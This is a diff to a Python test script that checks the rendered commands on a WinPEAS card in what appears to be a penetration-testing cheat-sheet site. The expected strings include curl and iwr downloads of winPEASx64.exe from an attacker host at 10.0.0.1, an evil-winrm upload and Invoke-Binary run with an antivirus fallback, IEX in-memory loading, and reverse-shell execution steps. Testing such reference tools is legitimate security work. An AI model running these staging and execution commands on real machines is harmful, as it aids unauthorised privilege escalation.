@@ -529,10 +529,12 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
             steps:[...c.querySelectorAll('.cmd-list > .cmd-block')].filter(b=>!b.classList.contains('access-hide')).map(b=>b.querySelector('code.cmd-code').textContent),
             fold:[...c.querySelectorAll('.fallback-wrap .cmd-block')].filter(b=>!b.classList.contains('access-hide')).map(b=>[b.querySelector('code.cmd-code').textContent,(b.querySelector('.fallback-when')||{}).textContent||''])}""", cid)
     w = rv('v3-sa-37')
-    # 2026-12-12: everything stages in %TEMP%, every on-box line is cmd /c wrapped
-    chk('WinPEAS card on an RDP box: echo %TEMP%, Remmina, the tsclient copy, the file check, then the run',
+    # Foreground runs display output and keep a copy; cmd reverse shells still run in the background.
+    tee = 'powershell -NoProfile -Command "& (Join-Path $env:TEMP \'wp.exe\') 2>&1 | Tee-Object -FilePath (Join-Path $env:TEMP \'wp.txt\')"'
+    chk('WinPEAS card on an RDP box: echo %TEMP%, Remmina, the tsclient copy, the file check, then view-and-save run',
         w['on'] == ['RDP'] and w['steps'][1] == 'cmd /c "echo %TEMP%"' and w['steps'][2] == '' and w['steps'][3] == 'cmd /c "copy \\\\tsclient\\evil\\winPEASx64.exe %TEMP%\\wp.exe"'
-        and w['steps'][4] == 'cmd /c "if exist %TEMP%\\wp.exe (echo OK) else (echo MISSING)"' and w['steps'][5] == 'cmd /c "%TEMP%\\wp.exe > %TEMP%\\wp.txt 2>&1"', str(w['steps'][:6]))
+        and w['steps'][4] == 'cmd /c "if exist %TEMP%\\wp.exe (echo OK) else (echo MISSING)"' and w['steps'][5] == tee
+        and 'cmd /c "type %TEMP%\\wp.txt"' in w['steps'], str(w['steps'][:6]))
     chk('no C:\\Windows\\Temp left on the WinPEAS card, and every on-box line is cmd /c, upload/download, Invoke-Binary or an IEX in-memory load',
         js("""const L=data.find(i=>i.id==='v3-sa-37').alternatives.filter(a=>!a.step&&!a.sample&&a.env!=='kali');
             return !L.some(a=>/Windows\\\\Temp/.test(a.cmd))&&L.every(a=>/^(cmd \\/c "|upload |download |Invoke-Binary |powershell -ep bypass -c "IEX|IEX\\(|powershell -NoProfile -Command "|tasklist \\/FI )/.test(a.cmd))"""))
@@ -581,21 +583,24 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
     chk('WinPEAS picker: cmd (rev shell) · PowerShell (evil-winrm) · RDP', on[1:] == ['cmd (rev shell)', 'PowerShell (evil-winrm)', 'RDP'], str(on))
     js("setAccessChoice('v3-sa-37','PowerShell (evil-winrm)');renderAll()"); page.wait_for_timeout(500)
     pw = rv('v3-sa-37')
-    chk('PowerShell route: no & outside quotes, no start /b; curl/iwr/upload folded, Invoke-Binary folded, foreground run, download back',
+    chk('PowerShell route: no & outside quotes, no start /b; curl/iwr/upload folded, Invoke-Binary folded, view-and-save run, download back',
         not any(__import__('re').sub(r"'[^']*'|\"[^\"]*\"|\\d?>&\\d", '', c).count('&') for c in pw['steps'])
         and not any('start /b' in c for c in pw['steps'] + [f for f, _ in pw['fold']])
         and any(c.startswith('cmd /c "curl http://10.0.0.1:8081/winPEASx64.exe -o %TEMP%') for c, _ in pw['fold'])
         and any(c.startswith('cmd /c "powershell -c iwr http://10.0.0.1:8081/winPEASx64.exe -OutFile %TEMP%') for c, _ in pw['fold'])
         and any(c == 'upload /home/mark/evil/winPEASx64.exe C:/Users/<USER>/AppData/Local/Temp/wp.exe' for c, _ in pw['fold'])
         and any(c == 'Invoke-Binary /home/mark/evil/winPEASx64.exe' and 'AV ate the file' in t for c, t in pw['fold'])
-        and 'cmd /c "%TEMP%\\wp.exe > %TEMP%\\wp.txt 2>&1"' in pw['steps'] and 'download C:/Users/<USER>/AppData/Local/Temp/wp.txt wp.txt' in pw['steps'], str(pw['steps']))
+        and tee in pw['steps'] and 'cmd /c "type %TEMP%\\wp.txt"' in pw['steps']
+        and 'download C:/Users/<USER>/AppData/Local/Temp/wp.txt wp.txt' in pw['steps'], str(pw['steps']))
     js("setAccessChoice('v3-sa-37','cmd (rev shell)');renderAll()"); page.wait_for_timeout(500)
     sb = rv('v3-sa-37')
     # a rev shell cannot hold a 10-minute foreground run: Start-Process detaches it, start /b is the fallback
-    chk('cmd route: detached Start-Process run, start /b folded, tasklist and taskkill to watch and stop it, no evil-winrm upload/download/Invoke-Binary anywhere',
+    chk('cmd route: detached Start-Process run, start /b folded, process checks optional, no evil-winrm upload/download/Invoke-Binary anywhere',
         any(c.startswith('powershell -NoProfile -Command "$p = Start-Process') and "'wp.txt'" in c for c in sb['steps'])
         and any(c == 'cmd /c "start /b %TEMP%\\wp.exe > %TEMP%\\wp.txt 2>&1"' for c, _ in sb['fold'])
-        and 'tasklist /FI "IMAGENAME eq wp.exe"' in sb['steps'] and 'cmd /c "taskkill /F /IM wp.exe"' in sb['steps']
+        and 'tasklist /FI "IMAGENAME eq wp.exe"' in [c for c, _ in sb['fold']]
+        and 'cmd /c "taskkill /F /IM wp.exe"' in [c for c, _ in sb['fold']]
+        and 'cmd /c "type %TEMP%\\wp.txt"' in sb['steps']
         and not any(c.startswith(('download ', 'upload ', 'Invoke-Binary')) for c in sb['steps'] + [f for f, _ in sb['fold']]), str(sb['steps']))
     # 2026-12-12: shell route - winPEAS chain intact; Seatbelt lives on v3-sa-37b now
     # (sample output blocks may mention Seatbelt as a pointer; those are not commands)
